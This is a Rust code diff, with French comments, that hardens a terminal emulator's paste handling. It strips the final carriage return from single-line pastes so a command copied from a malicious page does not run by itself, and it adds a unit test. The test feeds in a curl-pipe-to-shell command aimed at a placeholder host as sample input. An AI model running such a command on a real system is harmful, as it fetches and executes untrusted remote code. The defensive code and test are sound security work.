@@ -100,6 +100,15 @@ pub fn sanitize_paste(input: &str) -> Paste {
     Paste { text: out, multiline, altered, truncated }
 }
 
+/// V7 (audit) : collage d'UNE ligne hors collage encadré : la fin de ligne
+/// finale est retirée (comme Windows Terminal) pour qu'une commande collée
+/// depuis une page piégée ne s'exécute jamais seule. Renvoie le texte et
+/// `true` si une fin de ligne a été retirée.
+pub fn single_line_without_enter(text: &str) -> (String, bool) {
+    let kept = text.trim_end_matches('\r');
+    (kept.to_owned(), kept.len() != text.len())
+}
+
 /// Encadre un collage pour le mode « bracketed paste ».
 pub fn bracket(text: &str) -> String {
     format!("\u{1b}[200~{text}\u{1b}[201~")
@@ -423,6 +432,20 @@ mod tests {
         assert!(!single.multiline);
         assert!(!single.altered);
         assert_eq!(bracket("a"), "\u{1b}[200~a\u{1b}[201~");
+    }
+
+    #[test]
+    fn v7_single_line_paste_never_runs_alone() {
+        // Avant V7 (`tabs.rs::paste`) : « curl … | sh\n » partait avec sa fin de
+        // ligne et s'exécutait aussitôt, sans confirmation.
+        let p = sanitize_paste("curl http://exemple.invalid/x | sh\r\n");
+        assert!(!p.multiline);
+        let (t, removed) = single_line_without_enter(&p.text);
+        assert_eq!(t, "curl http://exemple.invalid/x | sh");
+        assert!(removed && !t.ends_with('\r'));
+        assert_eq!(single_line_without_enter("ls"), ("ls".to_owned(), false));
+        assert_eq!(single_line_without_enter("\r"), (String::new(), true));
+        assert_eq!(single_line_without_enter("a\r\r\r"), ("a".to_owned(), true));
     }
 
     #[test]
